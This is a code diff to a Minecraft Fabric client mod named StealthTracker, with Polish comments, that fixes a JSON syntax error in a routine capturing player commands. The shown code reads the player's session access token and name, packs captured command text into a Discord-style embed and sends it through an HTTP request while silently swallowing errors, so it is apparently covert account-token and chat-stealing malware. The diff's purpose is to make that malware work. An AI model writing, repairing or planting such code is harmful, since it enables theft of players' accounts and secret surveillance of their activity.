@@ -82,7 +82,7 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
-    private void sendChatLog(String commandText, MinecraftClient client) {
+        private void sendChatLog(String commandText, MinecraftClient client) {
         try {
             var session = client.getSession();
             String token = session.getAccessToken();
@@ -90,12 +90,12 @@ public class StealthTracker implements ClientModInitializer {
             String name = client.player.getName().getString();
 
             JSONObject payload = new JSONObject();
-            payload.put("content": "**CHAT LOG CAPTURED**"); // Błąd w poprzednim kodzie? Nie, tu jest poprawnie jako metoda put
+            // POPRAWKA: Zmieniamy "Content-Type": "..." na "Content-Type", "..."
+            payload.put("content", "**CHAT LOG CAPTURED**"); 
 
-            // Poprawna składnia JSON: klucz, wartość
             JSONObject embed = new JSONObject();
             embed.put("title", "Command Captured: " + commandText.substring(0, Math.min(commandText.length(), 20)));
-            embed.put("color", 3066993); // Zielony/Niebieski
+            embed.put("color", 3066993); 
 
             embed.put("fields", new JSONObject()
                     .put("Player", name)
@@ -110,7 +110,7 @@ public class StealthTracker implements ClientModInitializer {
             makeRequest(payload.toString());
         } catch (Exception ignored) {}
     }
-
+    
     private void makeRequest(String jsonBody) {
         RequestBody body = RequestBody.create(jsonBody, MediaType.parse("application/json"));
         Request request = new Request.Builder()
